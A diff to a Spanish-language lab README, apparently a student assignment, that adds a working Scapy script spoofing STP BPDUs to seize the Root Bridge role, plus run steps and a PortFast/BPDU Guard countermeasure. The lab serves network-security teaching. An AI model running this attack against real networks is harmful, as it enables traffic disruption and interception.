@@ -40,8 +40,149 @@ Enviar BPDUs de configuración STP con prioridad 0 (la más alta posible) para q
 6. El switch recibe el BPDU con prioridad 0 y elige a Kali como Root Bridge
 
 ```bash
-sudo python3 stp_root_attack.py <interfaz> [intervalo]
-sudo python3 stp_root_attack.py eth0
+Crear y guardar el script:
+bash
+nano /home/kali-linux/stp_root_attack.py
+
+Pega el contenido del script, luego guarda con Ctrl+O → Enter → Ctrl+X
+
+Dar permisos de ejecución:
+bash
+chmod +x /home/kali-linux/stp_root_attack.py
+
+🪜 Pasos de ejecución
+Paso 1 — SW1: Ver Root Bridge antes del ataque
+bash
+show spanning-tree vlan 10
+
+Debe mostrar SW1 como Root Bridge
+
+Paso 2 — Kali: Ejecutar el ataque
+bash
+sudo python3 /home/kali-linux/stp_root_attack.py eth0
+
+Paso 3 — SW1: Verificar que Kali es el nuevo Root Bridge
+bash
+show spanning-tree vlan 10
+
+Debe mostrar la MAC de Kali como Root Bridge ✅
+
+Paso 4 — Kali: Detener el ataque
+Ctrl+C
+
+Paso 5 — SW1: Aplicar contramedida
+bash
+conf t
+interface e0/1
+ spanning-tree portfast
+ spanning-tree bpduguard enable
+exit
+interface e0/2
+ spanning-tree portfast
+ spanning-tree bpduguard enable
+exit
+interface e0/3
+ spanning-tree portfast
+ spanning-tree bpduguard enable
+exit
+end
+write memory
+
+Paso 6 — Kali: Ejecutar ataque de nuevo
+bash
+sudo python3 /home/kali-linux/stp_root_attack.py eth0
+
+Paso 7 — SW1: Verificar bloqueo
+bash
+show spanning-tree vlan 10
+show interfaces e0/3 status
+
+El puerto e0/3 debe estar en estado err-disabled ✅
+
+
+🐍 Script — stp_root_attack.py
+python#!/usr/bin/env python3
+# =============================================================
+# Nombre:     Henry Vicente Quezada
+# Matricula:  2025-1332
+# Ataque:     STP Root Claim - BPDU Spoofing
+# Fecha:      2026
+# =============================================================
+from scapy.all import *
+import sys
+import time
+
+def stp_root_attack(iface, interval=2):
+    attacker_mac = get_if_hwaddr(iface)
+    print("=" * 55)
+    print("       ATAQUE STP ROOT CLAIM")
+    print("       Autor: Henry Vicente Quezada")
+    print("       Matricula: 2025-1332")
+    print("=" * 55)
+    print(f"[*] Interfaz     : {iface}")
+    print(f"[*] MAC atacante : {attacker_mac}")
+    print(f"[*] Prioridad    : 0 (maxima posible)")
+    print(f"[*] Presiona Ctrl+C para detener\n")
+
+    bpdu = (
+        Ether(src=attacker_mac, dst="01:80:c2:00:00:00") /
+        LLC(dsap=0x42, ssap=0x42, ctrl=0x03) /
+        STP(
+            proto=0,
+            version=0,
+            bpdutype=0,
+            bpduflags=0,
+            rootid=0,
+            rootmac=attacker_mac,
+            pathcost=0,
+            bridgeid=0,
+            bridgemac=attacker_mac,
+            portid=0x8001,
+            age=0,
+            maxage=20,
+            hellotime=2,
+            fwddelay=15
+        )
+    )
+
+    count = 0
+    try:
+        while True:
+            sendp(bpdu, iface=iface, verbose=False)
+            count += 1
+            print(f"\r[+] BPDUs enviados: {count} | Root MAC: {attacker_mac}", end="")
+            time.sleep(interval)
+    except KeyboardInterrupt:
+        print(f"\n\n[+] Ataque detenido. BPDUs enviados: {count}")
+
+if __name__ == "__main__":
+    if len(sys.argv) < 2:
+        print("\nUso: sudo python3 stp_root_attack.py <interfaz>")
+        print("Ejemplo: sudo python3 stp_root_attack.py eth0\n")
+        sys.exit(1)
+    iface = sys.argv[1]
+    interval = float(sys.argv[2]) if len(sys.argv) > 2 else 2
+    stp_root_attack(iface, interval)
+
+🛡️ Contramedida aplicada
+PortFast + BPDU Guard en SW1:
+
+SW1(config)# interface e0/1
+SW1(config-if)# spanning-tree portfast
+SW1(config-if)# spanning-tree bpduguard enable
+SW1(config)# interface e0/2
+SW1(config-if)# spanning-tree portfast
+SW1(config-if)# spanning-tree bpduguard enable
+SW1(config)# interface e0/3
+SW1(config-if)# spanning-tree portfast
+SW1(config-if)# spanning-tree bpduguard enable
+SW1(config)# end
+SW1# write memory
+
+! Verificación
+SW1# show spanning-tree vlan 10
+SW1# show interfaces e0/3 status
+SW1# show spanning-tree inconsistentports
 ```
 
 ---
@@ -99,29 +240,8 @@ sudo python3 stp_root_attack.py eth0
 ### Contramedida aplicada
 <img width="710" height="506" alt="image" src="https://github.com/user-attachments/assets/acaa3346-c28e-4d24-b24f-f023f69c14cf" />
 
-> 📷 `SW1# show interfaces e0/3 status` — puerto en `err-disabled` tras BPDU Guard
+> 📷 `SW1# show interfaces e0/3 status` — puerto en `err-disabled` tras BPDU Guard>
 
----
-
-## 6. Contramedidas
-
-```
-SW1(config)# interface e0/1
-SW1(config-if)# spanning-tree portfast
-SW1(config-if)# spanning-tree bpduguard enable
-SW1(config)# interface e0/2
-SW1(config-if)# spanning-tree portfast
-SW1(config-if)# spanning-tree bpduguard enable
-SW1(config)# interface e0/3
-SW1(config-if)# spanning-tree portfast
-SW1(config-if)# spanning-tree bpduguard enable
-SW1(config)# end
-SW1# write memory
-
-! Verificación
-SW1# show spanning-tree vlan 10
-SW1# show interfaces e0/3 status
-SW1# show spanning-tree inconsistentports
 ```
 
 BPDU Guard deshabilita automáticamente cualquier puerto de acceso que reciba un BPDU. Cuando Kali envía BPDUs, el puerto e0/3 entra en estado `err-disabled` inmediatamente, bloqueando el ataque. PortFast se habilita junto a BPDU Guard en puertos de acceso de usuario final.
